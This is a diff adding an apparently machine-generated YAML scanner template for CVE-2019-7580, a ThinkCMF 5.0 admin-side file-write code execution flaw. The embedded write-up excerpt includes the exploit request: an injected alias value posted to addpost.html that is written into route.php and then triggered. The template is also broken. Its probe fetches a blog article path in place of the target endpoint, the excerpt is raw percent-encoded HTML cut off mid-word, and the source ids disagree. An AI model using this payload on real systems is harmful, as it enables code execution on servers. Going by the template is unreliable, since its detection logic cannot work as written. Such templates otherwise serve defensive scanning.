@@ -1,0 +1,129 @@
+Id:
+VulnIde: 'vuln-Tss-20092'
+Name: 'CVE-2019-7580 thinkcmf-5.0.190111后台任意文件写入导致的代码执行'
+CVEId: 'CVE-2019-7580'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/youaregoo/article/details/82219722'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2019-7580 thinkcmf-5.0.190111后台任意文件写入导致的代码执行
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E# CVE-2019-7580 thinkcmf-5.0.190111后台任意文件写入导致的代码执行%3C/h1%3E
+  %3Ch1%3E0x00 环境搭建%3C/h1%3E
+  %3Cp%3E首先去thinkcmf下载5.0的最新版%3Cbr%3E
+  %3Ca href="https://github.com/thinkcmf/thinkcmf/archive/5.0.190111.zip"%3Ehttps://github.com/thinkcmf/thinkcmf/archive/5.0.190111.zip%3C/a%3E%3Cbr%3E
+  切换到web根目录下，比如/var/www，然后新建一个目录：ThinkCMF-5.0.190111%3Cbr%3E
+  把除public目录外的文件都移动到ThinkCMF-5.0.190111下。然后修改index.php，将其中的%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edefine('CMF_ROOT', __DIR__ . '/../');
+  %3C/pre%3E
+  %3Cp%3E修改为%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edefine('CMF_ROOT', __DIR__ . '/ThinkCMF-5.0.190111/');
+  %3C/pre%3E
+  %3Cp%3E然后一步步完成安装。%3Cbr%3E
+  参考：https://blog.csdn.net/youaregoo/article/details/82219722%3C/p%3E
+  %3Ch1%3E0x01 利用过程：%3C/h1%3E
+  %3Cp%3E后台登录状态下，%3Cbr%3E
+  1、将payload插入数据库并读取然后写入data/conf/route.php文件%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /portal/admin_category/addpost.html
+  parent_id=0&name=111&alias=a'=>array(%22%22)%2csleep(5)%2c'b
+  %3C/pre%3E
+  %3Cp%3E2、然后访问：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E/portal/admin_category/index.html
+  %3C/pre%3E
+  %3Cp%3E触发%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Einclude data/conf/route.php 
+  %3C/pre%3E
+  %3Cp%3E操作，执行p
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-64547）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=164547
+  https://github.com/BaizeSec/bylibrary/tree/main/docs
+  https://github.com/thinkcmf/thinkcmf/archive/5.0.190111.zip
+  https://github.com/thinkcmf/thinkcmf/archive/5.0.190111.zip%3C/a%3E%3Cbr%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2019-7580 thinkcmf-5.0.190111后台任意文件写入导致的代码执行
+    Description: |
+      【语料描述】CVE-2019-7580 thinkcmf-5.0.190111后台任意文件写入导致的代码执行
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E# CVE-2019-7580 thinkcmf-5.0.190111后台任意文件写入导致的代码执行%3C/h1%3E
+      %3Ch1%3E0x00 环境搭建%3C/h1%3E
+      %3Cp%3E首先去thinkcmf下载5.0的最新版%3Cbr%3E
+      %3Ca href="https://github.com/thinkcmf/thinkcmf/archive/5.0.190111.zip"%3Ehttps://github.com/thinkcmf/thinkcmf/archive/5.0.190111.zip%3C/a%3E%3Cbr%3E
+      切换到web根目录下，比如/var/www，然后新建一个目录：ThinkCMF-5.0.190111%3Cbr%3E
+      把除public目录外的文件都移动到ThinkCMF-5.0.190111下。然后修改index.php，将其中的%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edefine('CMF_ROOT', __DIR__ . '/../');
+      %3C/pre%3E
+      %3Cp%3E修改为%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edefine('CMF_ROOT', __DIR__ . '/ThinkCMF-5.0.190111/');
+      %3C/pre%3E
+      %3Cp%3E然后一步步完成安装。%3Cbr%3E
+      参考：https://blog.csdn.net/youaregoo/article/details/82219722%3C/p%3E
+      %3Ch1%3E0x01 利用过程：%3C/h1%3E
+      %3Cp%3E后台登录状态下，%3Cbr%3E
+      1、将payload插入数据库并读取然后写入data/conf/route.php文件%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /portal/admin_category/addpost.html
+      parent_id=0&name=111&alias=a'=>array(%22%22)%2csleep(5)%2c'b
+      %3C/pre%3E
+      %3Cp%3E2、然后访问：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E/portal/admin_category/index.html
+      %3C/pre%3E
+      %3Cp%3E触发%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Einclude data/conf/route.php 
+      %3C/pre%3E
+      %3Cp%3E操作，执行p
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-64547）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-64547)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-64547). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
